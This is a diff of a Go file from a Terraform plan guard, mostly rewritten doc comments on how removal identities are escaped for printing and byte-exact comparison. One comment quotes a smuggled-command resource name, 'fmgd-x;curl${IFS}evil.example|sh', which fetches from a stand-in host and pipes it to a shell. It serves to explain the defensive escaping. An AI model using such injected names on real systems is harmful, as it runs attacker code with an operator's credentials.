@@ -9,8 +9,14 @@ import (
 	"github.com/dimipaun/fugaro/internal/shellword"
 )
 
-// An owner's delete list names addresses, and an address is not an object
-// (design §6 item 5, plan Task 6.3): the same address can carry one object
+// Nothing reads this file's entries any more: the owner's delete list and the
+// command that wrote it retired (DG1b, DG1c, D3427), and the guard judges a
+// removal by what it deletes. What stays is the encoding and the reason it is
+// shaped this way — the loop it was built to close is the reason its text is
+// what the gate compares and prints — and DG2 takes the rest with the flag.
+//
+// The rule the entries were built on: an address is not an object
+// (design §6 item 5, plan Task 6.3). The same address can carry one object
 // today and another one later, so an approval of "the delete at B" would stay
 // a standing permission to delete whatever a later managed plan puts at B.
 // What closes it is the before view: terraform writes a destroy or a replace
@@ -57,11 +63,12 @@ import (
 // the rule may fall back to.
 //
 // One more thing the identity is, and the reason the escaping below does more
-// than separate parts: it is the text a refusal PRINTS for the owner to copy
-// into `fugaro allow-delete`. The loop the delete list works by — the apply
-// refuses and names the object, the owner records it, the next plan passes —
-// closes only when what the refusal printed is byte for byte what the gate
-// compares, and a sentence this program writes puts the values it carries
+// than separate parts: it is the text a refusal PRINTS for its reader, and what
+// a refusal prints has to be byte for byte the text the gate compares — the
+// loop the delete list worked by (the apply refusing, the owner recording what
+// it printed, the next plan passing) closed only so, and the escaping stays
+// because the text is still the gate's own reading of the plan. A sentence this
+// program writes puts the values it carries
 // through safetext.Field or safetext.MultiLine, both of which rewrite what
 // they do not expect (Field additionally cuts it at its own bound, and both
 // rebuild a line with strings.Fields, which collapses a run of whitespace and
@@ -157,10 +164,11 @@ var removalNoInstanceAttribute = map[string]string{
 // approval — an entry with no Before approves nothing, whatever its address
 // says — so a list that lost its identities refuses every delete rather than
 // admitting every object at the addresses it names.
-// The two field names are also the owner's object's own (infra/managed's
-// DeleteList marshals a slice of these): an entry is one shape wherever it is
-// written, so the file the owner approves and the rule the gate applies cannot
-// disagree about what an entry is.
+// The two field names were also the owner's object's own (infra/managed's
+// DeleteList marshalled a slice of these, and it is gone with the rest of the
+// list): an entry was one shape wherever it was written, so the file the owner
+// approved and the rule the gate applied could not disagree about what an
+// entry is.
 type DeleteEntry struct {
 	Address string `json:"address"`
 	Before  string `json:"before"`
@@ -220,9 +228,9 @@ type RemovalIdentity struct {
 // TestRemovalIdentityStringIsInjective fails on it.
 //
 // The same escaping is what lets the string be PRINTED and pasted: a refusal
-// prints it for the owner to copy into fugaro allow-delete, the command
-// compares what it is given byte for byte, so the text printed has to be the
-// text compared — and every byte a value holds that a printer of this program
+// prints it, and the gate compares the plan's own text byte for byte, so the
+// text printed has to be the text compared — and every byte a value holds that
+// a printer of this program
 // would rewrite, drop or cut is escaped too (identityPart), which leaves the
 // identity one line of printable ASCII that safetext.Field and
 // safetext.MultiLine carry unchanged — and, the paste it is printed for being
@@ -260,9 +268,8 @@ func (i RemovalIdentity) String() string {
 // escaped too — as \x20, one of the printable escapes below, and not as a
 // backslash and a space (String's own doc records why the pair cannot be
 // written, and TestRemovalIdentityStringIsInjective fails without the
-// escaping). Quoting is deliberately not used: the identity is printed for the
-// owner to paste into fugaro allow-delete as ADDRESS=IDENTITY, and the command
-// compares it byte for byte.
+// escaping). Quoting is deliberately not used: the identity is printed as the
+// one line the gate compares the plan's own text against, byte for byte.
 //
 // The rest of the escaping is for the PRINTING: a refusal prints this identity
 // for its reader to copy back, and every sentence this program writes puts the
@@ -271,8 +278,8 @@ func (i RemovalIdentity) String() string {
 // rewrite, drop or cut what they do not expect, so an identity holding a
 // zero-width character, a bidi override, a non-breaking space, a tab or any
 // byte of its own outside printable ASCII would be printed as a DIFFERENT text
-// than the one an entry holds, and the loop refusal → copy → allow-delete
-// could never close. So every byte a value holds that those transforms would
+// than the one an entry holds, and what a refusal printed could never be the
+// text the gate compares. So every byte a value holds that those transforms would
 // not leave alone is escaped as well: a byte outside printable ASCII becomes
 // \xHH, a space among them, and a parenthesis too (identityValue), because the
 // sentence prints the identity inside a parenthetical of its own. The reader of
@@ -300,9 +307,9 @@ func identityPart(k, v string) string {
 // out of a refusal as ONE space — one byte short of the identity the gate
 // compares — and a value ending in a space, whose escape would be the
 // identity's last two bytes, would lose it entirely. That is the bug this
-// escaping closes: the refusal printed an identity its reader could copy into
-// fugaro allow-delete and that matched no removal, so the refused removal
-// could never be approved. An identity written this way holds no whitespace
+// escaping closes: the refusal printed an identity that matched no removal, so
+// the text it printed said something other than what the gate held. An
+// identity written this way holds no whitespace
 // but that separator, no two spaces in a row and none at either end, which is
 // what makes Field, MultiLine, the command's own trim of its argument
 // (approveArgument) and a terminal all leave it exactly as it is
@@ -312,7 +319,7 @@ func identityPart(k, v string) string {
 // and for a different reason: every refusal prints an identity INSIDE a
 // sentence of this program's own, whose parenthetical closes with ")" right
 // after it — "…(the plan removes type=… id=…)" — and the text a refusal prints
-// is the text its reader copies into fugaro allow-delete. An identity holding a
+// is the text the gate compares. An identity holding a
 // ")" of its own would end that sentence in two brackets the reader (and the
 // command, which takes the sentence's one bracket off a paste) could not tell
 // apart, so a ")" at that end of an argument is the sentence's and never the
@@ -328,10 +335,10 @@ func identityPart(k, v string) string {
 // not read whole (it checks a bucket object's bucket and not the object's own
 // name) — so an object named "fmgd-x;curl${IFS}evil.example|sh" reaches a
 // refusal with those bytes in its name. An identity that printed them raw
-// would be a command line: its reader pastes it, the shell reads the ";", and
-// the rest of the plan's name runs as a command of its own — with the
-// operator's credentials, which are the ones fugaro allow-delete writes the
-// owner's list with. Quoting is not open to this text (the command compares
+// would be a command line: its reader pastes it into a shell, the shell reads
+// the ";", and the rest of the plan's name runs as a command of its own — with
+// the reader's own credentials. Quoting is not open to this text (the gate
+// compares
 // what it is given byte for byte), so the bytes a shell reads in a way of its
 // own are escaped out of it instead: what shellword.Quote would quote, a value
 // here escapes (identitySafe). What is left of the line is the bytes
@@ -427,15 +434,13 @@ const RemovalIdentityPrintMax = 8192
 // (RemovalIdentityPrintMax): the printed text is the text an entry has to
 // hold, so a longer one is refused rather than cut.
 //
-// The type is part of that, and it is required rather than optional: the
-// printed identity is what `fugaro allow-delete` records, and that command
-// refuses any identity that does not begin with `type=` (internal/cli/allow_delete.go,
-// parseIdentity), so an identity without one is a text no entry can hold — the
-// refusal would print an approval its own fix cannot record, which is the loop
-// this identity exists to close. A plan's resource_changes entry always carries
-// a type (terraform 1.x writes one), so this is the fail-closed answer for a
-// hand-written plan rather than a case a provider produces, and it leaves the
-// refusal printing the reason instead of a pasteable-looking text (identityText).
+// The type is part of that, and it is required rather than optional: an
+// identity without one is a text no entry could hold — a refusal would print an
+// approval its own fix cannot record, which is the loop this identity exists to
+// close. A plan's resource_changes entry always carries a type (terraform 1.x
+// writes one), so this is the fail-closed answer for a hand-written plan rather
+// than a case a provider produces, and it leaves the refusal printing the
+// reason instead of a pasteable-looking text (identityText).
 func (i RemovalIdentity) Identifies() bool {
 	if i.Type == "" {
 		return false
@@ -533,12 +538,11 @@ func ApprovalFor(rc ResourceChange) DeleteEntry {
 // not name this address", which is the refusal Guard has always written for
 // it and the cover writes about the resource. The caller's own words say it.
 //
-// The sentence names the identity the plan shows, because the person who can
-// change the answer is the owner, and what they need is the object the plan
-// removes: it is what fugaro allow-delete records, and printing it is what
-// makes that loop possible at all. Every value in it that the plan or the
-// object wrote is one bounded field (safetext.Field): the sentence is printed,
-// and a plan is a document someone else's session may have written.
+// The sentence names the identity the plan shows: what its reader needs is the
+// object the plan removes, named as the gate itself names it. Every value in it
+// that the plan or the object wrote is one bounded field (safetext.Field): the
+// sentence is printed, and a plan is a document someone else's session may have
+// written.
 func Approves(entries []DeleteEntry, rc ResourceChange) (bool, string) {
 	id := RemovedIdentity(rc)
 	listed := slices.ContainsFunc(entries, func(e DeleteEntry) bool { return e.Address == rc.Address })
@@ -624,27 +628,21 @@ func identityText(id RemovalIdentity) string {
 	return "an object the plan does not identify (" + id.notIdentified() + ")"
 }
 
-// RemoveIdentityText is the identity of the object a removal takes away, as
-// the refusal a person reads names it, for the sentences about a removal whose
-// list approval is not the rule that refused it — the cover's own item for an
-// address the owner's list does not name. It is what the owner copies into
-// fugaro allow-delete, so it is the identity itself and not a description of
-// it, and the reason when the plan identifies nothing. It is printed unquoted
-// and without marks of the sentence's own: the owner pastes it, and a
-// surrounding pair of quotes would be characters the identity does not have
-// (the command strips one matched pair if a caller pastes them anyway, so the
-// two agree about what is printed here). Printed bare is safe because the text
-// holds no byte a shell reads in a way of its own (identitySafe): what a plan's
-// name carries — a separator, a pipe, a substitution, a glob — is escaped out
-// of it, so a reader who pastes it into a shell without quoting it runs fugaro
-// allow-delete with this identity and no other command. A value the identity
-// holds that carries a space, a backslash, a shell metacharacter or any byte
-// with no printable form is printed
-// escaped, exactly as the entry holds it (identityPart), and the whole
-// identity is printed through safetext.FieldUncut rather than Field — one
-// line of printable ASCII, uncut — so the text a refusal prints is the text an
-// entry compares. An identity longer than RemovalIdentityPrintMax is not
-// printed in part: the sentence says its length and that no entry could hold
-// it (notIdentified), which is the one answer that does not send its reader
-// around a loop that cannot close.
+// RemoveIdentityText is the identity of the object a removal takes away, as the
+// refusal a person reads names it — the identity itself, and not a description
+// of it, and the reason when the plan identifies nothing. It is printed
+// unquoted and without marks of the sentence's own: a surrounding pair of
+// quotes would be characters the identity does not have. Printed bare is safe
+// because the text holds no byte a shell reads in a way of its own
+// (identitySafe): what a plan's name carries — a separator, a pipe, a
+// substitution, a glob — is escaped out of it, so a reader who pastes it into a
+// shell without quoting it runs no command of the plan's making. A value the
+// identity holds that carries a space, a backslash, a shell metacharacter or
+// any byte with no printable form is printed escaped, exactly as the entry
+// holds it (identityPart), and the whole identity is printed through
+// safetext.FieldUncut rather than Field — one line of printable ASCII, uncut —
+// so the text a refusal prints is the text an entry compares. An identity
+// longer than RemovalIdentityPrintMax is not printed in part: the sentence says
+// its length and that no entry could hold it (notIdentified), which is the one
+// answer that does not send its reader around a loop that cannot close.
 func RemoveIdentityText(rc ResourceChange) string { return identityText(RemovedIdentity(rc)) }
